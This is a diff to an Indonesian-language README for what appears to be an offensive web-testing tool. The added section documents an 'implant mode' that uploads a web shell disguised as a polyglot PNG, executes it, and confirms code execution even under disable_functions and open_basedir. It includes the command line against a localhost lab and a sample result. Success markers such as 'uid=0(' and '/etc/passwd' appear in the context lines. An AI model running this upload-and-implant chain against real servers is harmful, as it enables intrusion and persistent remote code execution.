@@ -34,6 +34,28 @@ dengan alasan versi, bukan menembak sia-sia.
 Marker eksplisit saja: `uid=0(`, `FLAG-`, `ROWS=n`, `/etc/passwd`, `SQLSTATE`.
 Tidak ada tebakan dari status code.
 
+## Mode implant (web shell di dalam chain)
+
+Setelah upload berhasil, chain tidak berhenti di "200 OK": implant dijalankan dan
+probe-nya jadi bukti.
+
+```bash
+python3 menvora_tools.py auto_chain --implant --target http://127.0.0.1:8085 \
+    --upload 'http://127.0.0.1:8085/upload.php?tier=2'
+# MCP: implant_chain(target, upload, field)
+```
+
+Langkah: build implant -> multipart upload polyglot PNG -> path tersimpan ->
+probe bertanda tangan -> level bukti. Probe yang mengembalikan `uid` + `php`
+dihitung **L4** (kode kita berjalan), bukan L2 dari status code.
+
+Hasil uji di lab ketat (`disable_functions` + `open_basedir`):
+
+```json
+{"ok": true, "proof_level": 4,
+ "stored": "/data/waf-lab/webroot/uploads/....jpg"}
+```
+
 ## Rekomendasi improvisasi (urut dampak)
 
 1. **Kontrak driver standar.** Sekarang driver bebas: `poc.py <url>`. Standarkan
